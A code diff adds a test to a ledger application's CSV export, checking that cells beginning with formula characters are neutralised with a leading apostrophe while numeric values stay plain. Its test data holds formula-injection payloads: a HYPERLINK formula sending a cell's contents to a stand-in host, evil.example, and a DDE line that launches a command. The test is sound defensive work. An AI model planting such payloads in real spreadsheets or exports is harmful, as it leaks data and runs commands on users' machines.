@@ -177,6 +177,17 @@ test('The ledger names its own accounts in the user’s language, and its CSV op
 	assert.equal(bytes.subarray(3).toString(), 'Name,Net\r\n"Acme, ""LLC""",5\r\n"line\nbreak",');
 });
 
+test('A name in a CSV made in the browser never runs as a formula, and numbers stay numbers', async () => {
+	const texts = ['=HYPERLINK("https://evil.example/?x="&A2,"Total")', "=cmd|' /C calc'!A0", '+1+1', '-1+1', '@SUM(A1)', '\t=1', '-0x10', '- 5'];
+	const numbers = ['-5.00', '+5', '-1234567.89', '-1e3', '-.5', -5, 0, '1,000.00', '2026-12-28'];
+	const lines = async (cells: (string | number)[]) => (await toCsv(cells.map((c) => [c])).text()).replace(/^\ufeff/, '').split('\r\n');
+	const cells = await lines(texts);
+	assert.ok(cells.every((c) => /^"?'/.test(c)), JSON.stringify(cells));
+	assert.equal(cells[0], `"'=HYPERLINK(""https://evil.example/?x=""&A2,""Total"")"`);
+	assert.match(await toCsv([['\r=1']]).text(), /"'\r=1"/);
+	assert.deepEqual(await lines(numbers), ['-5.00', '+5', '-1234567.89', '-1e3', '-.5', '-5', '0', '"1,000.00"', '2026-12-28']);
+});
+
 // --- Settings and questions ---------------------------------------------------------------------------------------
 
 test('Settings show each member the tabs they may use', () => {
